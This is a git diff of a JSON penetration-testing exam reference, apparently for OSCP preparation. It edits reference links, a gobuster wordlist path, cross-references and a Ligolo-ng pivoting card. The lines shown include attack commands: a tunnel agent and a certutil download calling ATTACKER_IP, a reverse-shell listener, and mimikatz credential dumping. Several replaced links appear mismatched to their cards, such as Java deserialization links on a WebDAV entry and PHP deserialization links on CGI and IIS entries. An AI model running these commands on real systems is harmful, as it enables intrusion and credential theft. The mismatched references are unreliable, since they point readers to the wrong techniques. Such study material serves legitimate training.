+    "label": "HackTricks – Drupal",
+    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/pentesting-web/drupal.html"
    },
    {
-    "label": "HackTricks – SSTI",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/ssti-server-side-template-injection/index.html"
+    "label": "PayloadsAllTheThings",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
    }
   ],
   "tools": [
@@ -7811,12 +7823,12 @@
   ],
   "links": [
    {
-    "label": "SSTI Detection Methodology",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/ssti-server-side-template-injection/index.html"
+    "label": "HackTricks – Web Pentesting",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/index.html"
    },
    {
-    "label": "PayloadsAllTheThings – SSTI",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Server%20Side%20Template%20Injection"
+    "label": "PayloadsAllTheThings",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
    }
   ],
   "tools": [
@@ -7903,18 +7915,19 @@
     "explanation": "8.3 short-name enumeration, which finds files and directories a wordlist never will"
    },
    {
-    "cmd": "gobuster dir -u http://$IP -w /usr/share/seclists/Discovery/Web-Content/IIS.fuzz.txt",
-    "explanation": "An IIS-specific wordlist pass for .asp, .aspx, .config and .asmx content"
+    "cmd": "gobuster dir -u http://$IP -w /usr/share/seclists/Discovery/Web-Content/Web-Servers/IIS.txt",
+    "explanation": "An IIS-specific wordlist pass for .asp, .aspx, .config and .asmx content",
+    "note": "SecLists moved the IIS list under Web-Servers/ and dropped the .fuzz infix."
    }
   ],
   "links": [
    {
-    "label": "HackTricks – Bypass Filters",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/command-injection.html"
+    "label": "HackTricks – IIS",
+    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/pentesting-web/iis-internet-information-services.html"
    },
    {
-    "label": "PayloadsAllTheThings – Cmd Injection",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Command%20Injection"
+    "label": "IIS ShortName Scanner",
+    "url": "https://github.com/irsdl/IIS-ShortName-Scanner"
    }
   ],
   "tools": [
@@ -8005,12 +8018,12 @@
   ],
   "links": [
    {
-    "label": "PayloadsAllTheThings – XXE",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/XXE%20Injection"
+    "label": "HackTricks – Web Pentesting",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/index.html"
    },
    {
-    "label": "PortSwigger – Blind XXE",
-    "url": "https://portswigger.net/web-security/xxe/blind"
+    "label": "PayloadsAllTheThings",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
    }
   ],
   "tools": [
@@ -8097,12 +8110,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – Java Deserialization",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/deserialization/java-dns-deserialization-and-gadgetprobe.html"
+    "label": "HackTricks – Web Pentesting",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/index.html"
    },
    {
-    "label": "Ysoserial GitHub",
-    "url": "https://github.com/frohoff/ysoserial"
+    "label": "PayloadsAllTheThings",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
    }
   ],
   "tools": [
@@ -8188,12 +8201,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – PHP Deserialization",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/deserialization/php-deserialization.html"
+    "label": "HackTricks – Web Pentesting",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/index.html"
    },
    {
-    "label": "PayloadsAllTheThings – PHP Deser",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Insecure%20Deserialization/PHP.md"
+    "label": "PayloadsAllTheThings",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
    }
   ],
   "tools": [
@@ -8279,12 +8292,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – Python Deserialization",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/deserialization/python-yaml-deserialization.html"
+    "label": "HackTricks – Web Pentesting",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/index.html"
    },
    {
-    "label": "PayloadsAllTheThings – Python Deser",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Insecure%20Deserialization/Python.md"
+    "label": "PayloadsAllTheThings",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
    }
   ],
   "tools": [
@@ -8378,12 +8391,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – .NET Deserialization",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/deserialization/dotnet-deserialization.html"
+    "label": "HackTricks – Web Pentesting",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/index.html"
    },
    {
-    "label": "PayloadsAllTheThings – .NET Deser",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Insecure%20Deserialization/DotNET.md"
+    "label": "PayloadsAllTheThings",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
    }
   ],
   "tools": [
@@ -8486,12 +8499,12 @@
   ],
   "links": [
    {
-    "label": "PayloadsAllTheThings – SSRF",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/tree/master/Server%20Side%20Request%20Forgery"
+    "label": "HackTricks – Web Pentesting",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/index.html"
    },
    {
-    "label": "PortSwigger – SSRF",
-    "url": "https://portswigger.net/web-security/ssrf"
+    "label": "PayloadsAllTheThings",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
    }
   ],
   "tools": [
@@ -8573,12 +8586,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – WebDAV",
-    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/pentesting-web/put-method-webdav.html"
+    "label": "HackTricks – Java Deserialization",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/deserialization/java-dns-deserialization-and-gadgetprobe.html"
    },
    {
-    "label": "Cadaver Manual",
-    "url": "https://www.mankier.com/1/cadaver"
+    "label": "Ysoserial GitHub",
+    "url": "https://github.com/frohoff/ysoserial"
    }
   ],
   "tools": [
@@ -8667,12 +8680,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – CGI",
-    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/pentesting-web/cgi.html"
+    "label": "HackTricks – PHP Deserialization",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/deserialization/php-deserialization.html"
    },
    {
-    "label": "Shellshock Exploit Guide",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/CVE%20Exploits/Shellshock.md"
+    "label": "PayloadsAllTheThings – PHP Deser",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Insecure%20Deserialization/PHP.md"
    }
   ],
   "tools": [
@@ -8761,12 +8774,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – IIS",
-    "url": "https://book.hacktricks.wiki/en/network-services-pentesting/pentesting-web/iis-internet-information-services.html"
+    "label": "HackTricks – PHP Deserialization",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/deserialization/php-deserialization.html"
    },
    {
-    "label": "IIS ShortName Scanner",
-    "url": "https://github.com/irsdl/IIS-ShortName-Scanner"
+    "label": "PayloadsAllTheThings",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
    }
   ],
   "tools": [
@@ -8855,12 +8868,12 @@
   ],
   "links": [
    {
-    "label": "HackTricks – PHP Wrappers",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/file-inclusion/index.html"
+    "label": "HackTricks – Web Pentesting",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/index.html"
    },
    {
-    "label": "PayloadsAllTheThings – PHP Wrappers",
-    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/File%20Inclusion/README.md#wrapper-phpfilter"
+    "label": "PayloadsAllTheThings",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
    }
   ],
   "tools": [
@@ -8944,12 +8957,12 @@
   ],
   "links": [
    {
-    "label": "PortSwigger – XSS",
-    "url": "https://portswigger.net/web-security/cross-site-scripting"
+    "label": "HackTricks – Web Pentesting",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/index.html"
    },
    {
-    "label": "HackTricks – XSS",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/xss-cross-site-scripting/index.html"
+    "label": "PayloadsAllTheThings",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
    }
   ],
   "tools": [
@@ -9028,12 +9041,12 @@
   ],
   "links": [
    {
-    "label": "PortSwigger – CSRF",
-    "url": "https://portswigger.net/web-security/csrf"
+    "label": "HackTricks – Web Pentesting",
+    "url": "https://book.hacktricks.wiki/en/pentesting-web/index.html"
    },
    {
-    "label": "HackTricks – CSRF",
-    "url": "https://book.hacktricks.wiki/en/pentesting-web/csrf-cross-site-request-forgery.html"
+    "label": "PayloadsAllTheThings",
+    "url": "https://github.com/swisskyrepo/PayloadsAllTheThings"
    }
   ],
   "tools": [
@@ -13479,7 +13492,14 @@
   ],
   "conditional": {
    "when": "whoami /priv shows SeDebugPrivilege (typically when you are already local admin or an equivalent context)"
-  }
+  },
+  "seeAlso": [
+   {
+    "id": "v3-adx-6",
+    "title": "LSASS credential dump methods",
+    "why": "the full set of LSASS dump methods"
+   }
+  ]
  },
  {
   "id": "v3-wpe-3",
@@ -14556,7 +14576,14 @@
     "note": "Needs an elevated shell. These two hives give the SAM; add SECURITY for LSA secrets."
    }
   ],
-  "install": "mimikatz is not on the target for you - transfer mimikatz.exe yourself. Kali ships a copy under /usr/share/windows-resources/mimikatz when that package is installed."
+  "install": "mimikatz is not on the target for you - transfer mimikatz.exe yourself. Kali ships a copy under /usr/share/windows-resources/mimikatz when that package is installed.",
+  "seeAlso": [
+   {
+    "id": "v3-sa-postwin",
+    "title": "Windows post-exploit — dump creds, check domain, pivot",
+    "why": "the AD version, which also checks domain membership"
+   }
+  ]
  },
  {
   "id": "v3-sa-postlinux",
@@ -14766,6 +14793,13 @@
     "cmd": "echo '========================================' && echo 'PROOF CAPTURE - SCREENSHOT THIS' && echo '========================================' && (cat /root/proof.txt 2>/dev/null || type C:\\Users\\Administrator\\Desktop\\proof.txt 2>nul) && echo '---' && whoami && hostname && (ip addr show tun0 2>/dev/null || ipconfig 2>nul) && echo '========================================'",
     "explanation": "One formatted capture with visible borders that tries both platforms, so a single screenshot is unambiguous",
     "note": "The 2>/dev/null and 2>nul redirections and the || fallbacks hide failures: an empty flag section means the file was not readable, not that the command worked."
+   }
+  ],
+  "seeAlso": [
+   {
+    "id": "v3-exam-3",
+    "title": "Proof & Screenshot Requirements",
+    "why": "what the exam guide requires a proof screenshot to show"
    }
   ]
  },
@@ -17202,7 +17236,14 @@
     "explanation": "RDP for a desktop session, when you need to see the host rather than script it"
    }
   ],
-  "install": "mimikatz is not installed on the target for you - transfer mimikatz.exe yourself. Kali ships a copy under /usr/share/windows-resources/mimikatz when the mimikatz package is installed."
+  "install": "mimikatz is not installed on the target for you - transfer mimikatz.exe yourself. Kali ships a copy under /usr/share/windows-resources/mimikatz when the mimikatz package is installed.",
+  "seeAlso": [
+   {
+    "id": "v3-sa-postwin-standalone",
+    "title": "Windows post-exploit — dump local creds & check for AD",
+    "why": "the standalone version, without the domain checks"
+   }
+  ]
  },
  {
   "id": "v3-ad-7",
@@ -17343,10 +17384,6 @@
    {
     "cmd": "clip C:\\Windows\\Temp\\agent.exe -connect ATTACKER_IP:11601 -ignore-cert",
     "explanation": "[CLIP->WIN] Run the agent on the target so it connects out to you. -ignore-cert is required because the proxy certificate is self-signed"
-   },
-   {
-    "cmd": "sudo ip route add 172.16.0.0/24 dev ligolo",
-    "explanation": "[KALI] Route the internal subnet through the ligolo interface. Replace 172.16.0.0/24 with the subnet you read off the agent's own ifconfig"
    }
   ],
   "links": [
@@ -17391,7 +17428,7 @@
    }
   ],
   "expected": "ipconfig /all showing two adapters with addresses on different subnets is the green light. The proxy prints a banner and then an agent-joined line naming the host and user. ifconfig inside the proxy lists the agent's own interfaces. After the tunnel is up and the route added, ip route on Kali shows the internal range pointed at dev ligolo, and a scan through it returns real results.",
-  "interpretation": "The full order is: create the tun interface once, start the proxy, get the agent running on the target, then inside the proxy select the session, read ifconfig, bring the tunnel up, and only then add the route on Kali. Skipping the session and tunnel-up steps is the usual reason the route exists and nothing on the far side answers. Read the subnet off the agent's own ifconfig - the 172.16.0.0/24 in the route command is an example, and routing a range you guessed will blackhole your own traffic instead. The clip-prefixed commands do not run on Kali: they put a Windows command on your clipboard for right-click paste into an RDP window. Check for the second NIC before deploying anything, because an agent on a single-homed host connects perfectly and gives you nothing. One version note: older builds bring the tunnel up with start, and newer builds renamed that command, so if start is not recognised list the available commands in the proxy rather than concluding the tunnel failed. The payoff, once routed, is that every tool works normally against real internal IPs with no proxychains - which is the reason to prefer this over a SOCKS proxy whenever you can get it.",
+  "interpretation": "The full order is: create the tun interface once, start the proxy, get the agent running on the target, then inside the proxy select the session, read ifconfig, bring the tunnel up, and only then add the route on Kali. Skipping the session and tunnel-up steps is the usual reason the route exists and nothing on the far side answers. Read the subnet off the agent's own ifconfig - the 172.16.0.0/24 in the route command is an example, and routing a range you guessed will blackhole your own traffic instead. The clip-prefixed commands do not run on Kali: they put a Windows command on your clipboard for right-click paste into an RDP window. Check for the second NIC before deploying anything, because an agent on a single-homed host connects perfectly and gives you nothing. One version note: older builds bring the tunnel up with start, and newer builds renamed that command, so if start is not recognised list the available commands in the proxy rather than concluding the tunnel failed. The payoff, once routed, is that every tool works normally against real internal IPs with no proxychains - which is the reason to prefer this over a SOCKS proxy whenever you can get it. The remaining Ligolo-ng commands — teardown, the alternative transports and the troubleshooting steps — are not repeated here; they are on the pivoting reference card, which is the complete treatment.",
   "decision": [
    {
     "set": "done_find",
@@ -17410,65 +17447,18 @@
     "when": "Agent will not call back, or will not run - outbound to 11601 is filtered or the binary is wrong for the architecture. Try the SOCKS alternatives"
    }
   ],
-  "alternatives": [
-   {
-    "cmd": "clip route print",
-    "explanation": "[CLIP->WIN] Routing table on the target - routes to internal ranges confirm what the second NIC reaches"
-   },
-   {
-    "cmd": "clip arp -a",
-    "explanation": "[CLIP->WIN] ARP cache on the target, which names hosts it has recently talked to"
-   },
-   {
-    "cmd": "sudo ip tuntap add user $(whoami) mode tun ligolo && sudo ip link set ligolo up",
-    "explanation": "[KALI] One-time setup: create the ligolo tun interface",
-    "note": "Once per Kali boot, and it must exist before any route can be added to it."
-   },
-   {
-    "cmd": "clip copy \\\\tsclient\\evil\\agent.exe C:\\Windows\\Temp\\agent.exe",
-    "explanation": "[CLIP->WIN] Copy the agent across from an RDP drive share",
-    "note": "Only works if your RDP session shares a local folder."
-   },
-   {
-    "cmd": "cd /usr/share/windows-resources/binaries && python3 -m http.server 80",
-    "explanation": "[KALI] Serve the agent binary over HTTP when there is no RDP drive share",
-    "note": "Serves whatever is in that directory on port 80 - confirm the agent binary is actually present."
-   },
-   {
-    "cmd": "clip certutil -urlcache -f http://ATTACKER_IP/ligolo-ng_agent_amd64.exe C:\\Windows\\Temp\\agent.exe",
-    "explanation": "[CLIP->WIN] Download the agent on the target with certutil",
-    "note": "The filename must match what you are serving, and certutil is itself a well-known detection."
-   },
-   {
-    "cmd": "ligolo-agent -connect ATTACKER_IP:11601 -ignore-cert &",
-    "explanation": "[LINUX TARGET] Run the agent directly when the foothold is Linux"
-   },
-   {
-    "cmd": "session",
-    "explanation": "[LIGOLO PROXY] Required step: select the agent session that just connected"
-   },
-   {
-    "cmd": "ifconfig",
-    "explanation": "[LIGOLO PROXY] Required step: read the agent's interfaces. The subnet that is not yours is the one to route"
-   },
-   {
-    "cmd": "start",
-    "explanation": "[LIGOLO PROXY] Required step: bring the tunnel up. Nothing routes until this has run"
-   },
-   {
-    "cmd": "nmap --reason -sT -Pn -p 21,22,80,139,445,3389,5985 172.16.0.0/24",
-    "explanation": "[KALI] Prove the route works by scanning through it",
-    "note": "-sT -Pn is deliberate: scan the internal range with real IPs, and keep the port list short."
-   },
-   {
-    "cmd": "listener_add --addr 0.0.0.0:4444 --to 127.0.0.1:4444 --tcp",
-    "explanation": "[LIGOLO PROXY] Catch reverse shells coming back from internal hosts, which cannot reach your Kali address directly"
-   }
-  ],
+  "alternatives": [],
   "conditional": {
    "when": "you need to reach a subnet you cannot route to, and you hold access on a host that may sit on both"
   },
-  "install": "ligolo-ng may not be present on a stock install - check with `which ligolo-proxy`, and have both the proxy and an agent binary for the target's architecture ready before exam day rather than during it."
+  "install": "ligolo-ng may not be present on a stock install - check with `which ligolo-proxy`, and have both the proxy and an agent binary for the target's architecture ready before exam day rather than during it.",
+  "seeAlso": [
+   {
+    "id": "v3-pivot-0",
+    "title": "Ligolo-ng — the pivot to reach for first",
+    "why": "the full Ligolo-ng reference, including teardown and troubleshooting"
+   }
+  ]
  },
  {
   "id": "v3-ad-9",
@@ -18082,7 +18072,14 @@
   "conditional": {
    "when": "AD CS is actually deployed in the domain — an Enrollment Services object exists in the configuration partition — and certipy find reports at least one template as vulnerable"
   },
-  "scope": "domain"
+  "scope": "domain",
+  "seeAlso": [
+   {
+    "id": "v3-adx-10",
+    "title": "ADCS ESC1-ESC8 deep dive",
+    "why": "the ESC-by-ESC deep dive"
+   }
+  ]
  },
  {
   "id": "v3-ad-13",
@@ -19407,7 +19404,14 @@
   ],
   "conditional": {
    "when": "you have local administrator or SYSTEM on a Windows host. Everything here needs that first, and nothing here escalates you on the host itself"
-  }
+  },
+  "seeAlso": [
+   {
+    "id": "v3-wpe-2",
+    "title": "SeDebugPrivilege exploitation",
+    "why": "how SeDebugPrivilege is obtained in the first place"
+   }
+  ]
  },
  {
   "id": "v3-adx-7",
@@ -19747,7 +19751,14 @@
   "conditional": {
    "when": "AD CS is deployed and certipy find reports at least one template or CA misconfiguration. Which ESC applies is decided by that output, not chosen in advance — if nothing is flagged, none of them apply"
   },
-  "scope": "domain"
+  "scope": "domain",
+  "seeAlso": [
+   {
+    "id": "v3-ad-12",
+    "title": "AD CS (Certificate Services) abuse",
+    "why": "the shorter AD CS overview"
+   }
+  ]
  },
  {
   "id": "v3-adx-11",
@@ -20922,6 +20933,13 @@
     "cmd": "sudo ip route del 172.16.0.0/24 dev ligolo",
     "explanation": "[KALI] Tear the route down before you move to another segment, so you do not confuse two subnets",
     "note": "Routing a subnet you are already on — or your own VPN subnet — will break your connectivity. Check the subnet before adding, and remove it when done."
+   }
+  ],
+  "seeAlso": [
+   {
+    "id": "v3-ad-8",
+    "title": "Pivoting with Ligolo-ng",
+    "why": "the short version, in the AD lateral-movement flow"
    }
   ]
  },
@@ -22857,8 +22875,9 @@
   "description": "24 hours after hacking to submit. Use OffSec template. Must include: executive summary, methodology, per-machine walkthrough with screenshots, remediation recommendations.",
   "commands": [
    {
-    "cmd": "cp /usr/share/offsec/templates/OSCP-OS-XXXXX-Exam-Report.docx oscp-report/",
-    "explanation": "Copy the official template. Verify this path exists on your own Kali, and otherwise download the template from your exam control panel"
+    "cmd": "ls /usr/share/offsec/templates/ 2>/dev/null || echo \"No local template on this Kali - download the current report template from the OSCP exam control panel\"",
+    "explanation": "Copy the official template. Verify this path exists on your own Kali, and otherwise download the template from your exam control panel",
+    "note": "There is no /usr/share/offsec/templates on this install, so the copy failed silently into a missing directory. This checks instead and tells you where the authoritative template actually comes from."
    },
    {
     "cmd": "libreoffice --writer oscp-report/OSCP-OS-XXXXX-Exam-Report.docx",
